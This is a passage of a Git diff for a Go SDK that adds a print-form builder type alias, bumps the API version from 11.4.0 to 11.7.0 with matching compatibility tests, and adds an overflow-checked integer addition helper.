++	// PrintDataBuilder fills a print form of a document (AutoDocument.Print).
++	PrintDataBuilder[PT any] = v1.PrintDataBuilder[PT]
+ )
+ 
+ // Catalog declares a catalog from its model T, which embeds entity.Catalog
+diff --git a/pkg/sdk/sdk.go b/pkg/sdk/sdk.go
+index 43dfce42..4efe7535 100644
+--- a/pkg/sdk/sdk.go
++++ b/pkg/sdk/sdk.go
+@@ -27,7 +27,7 @@ import (
+ )
+ 
+ // APIVersion is the semantic version of this API.
+-const APIVersion = "11.4.0"
++const APIVersion = "11.7.0"
+ 
+ // Compatible reports whether the platform's API serves a configuration built
+ // for version required: the same major version and at least its minor one.
+diff --git a/pkg/sdk/sdk_test.go b/pkg/sdk/sdk_test.go
+index 1e3d8a55..2358a347 100644
+--- a/pkg/sdk/sdk_test.go
++++ b/pkg/sdk/sdk_test.go
+@@ -4,8 +4,8 @@ import "testing"
+ 
+ func TestCompatible(t *testing.T) {
+ 	t.Parallel()
+-	if APIVersion != "11.4.0" {
+-		t.Fatalf("APIVersion = %q, want 11.4.0", APIVersion)
++	if APIVersion != "11.7.0" {
++		t.Fatalf("APIVersion = %q, want 11.7.0", APIVersion)
+ 	}
+ 	tests := []struct {
+ 		give string
+@@ -17,7 +17,10 @@ func TestCompatible(t *testing.T) {
+ 		{"11.2.0", true},
+ 		{"11.3.0", true},
+ 		{"11.4.0", true},
+-		{"11.5.0", false},
++		{"11.5.0", true},
++		{"11.6.0", true},
++		{"11.7.0", true},
++		{"11.8.0", false},
+ 		{"10.0.0", false},
+ 		{"12.0.0", false},
+ 		{"5.0", false},
+diff --git a/pkg/sdk/types/types.go b/pkg/sdk/types/types.go
+index 67c284fb..b70c666c 100644
+--- a/pkg/sdk/types/types.go
++++ b/pkg/sdk/types/types.go
+@@ -73,3 +73,6 @@ func NewRawAmountFromString(s string) (core.RawAmount, error) { return core.NewR
+ 
+ // ZeroRawAmount returns the additive identity.
+ func ZeroRawAmount() core.RawAmount { return core.ZeroRawAmount() }
++
++// CheckedAddInt64 adds two minor-unit or quantity values and fails on overflow.
++func CheckedAddInt64(a, b int64) (int64, error) { return core.CheckedAddInt64(a, b) }
